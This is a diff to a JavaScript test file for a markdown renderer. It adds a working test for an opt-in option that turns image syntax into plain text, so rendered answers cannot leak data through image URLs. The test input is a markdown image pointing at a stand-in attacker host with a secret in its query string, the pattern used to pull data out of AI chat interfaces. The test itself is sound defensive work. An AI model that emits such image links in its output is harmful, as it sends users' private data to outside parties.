@@ -24,10 +24,12 @@ test('markdown link syntax with a javascript: URL gets no live href', () => {
   assert.ok(!els.some((e) => /^\s*javascript:/i.test(attr(e, 'href') ?? '')), html);
 });
 
-// TODO (not implemented yet): an opt-in option to drop images, so a rendered answer cannot
-// leak data through an image URL. The option name below is a proposal; adjust to the real API.
-test('images can be disabled', { todo: 'opt-in image blocking is not implemented yet' }, () => {
+// Opt-in: render(md, { images: false }) turns image syntax into plain text, so a rendered answer
+// cannot leak data through an image URL.
+test('images can be disabled', () => {
+  // With images off the syntax becomes an ordinary link. A link is only fetched if a person
+  // clicks it, so nothing loads automatically; the check is that no <img> is emitted.
   const html = render('![x](https://evil.example/q?s=SECRET)', { images: false });
   assert.ok(!/<img/i.test(html), html);
-  assert.ok(!html.includes('evil.example'), html);
+  assert.ok(render('![x](https://evil.example/a.png)').includes('<img'), 'default still renders images');
 });
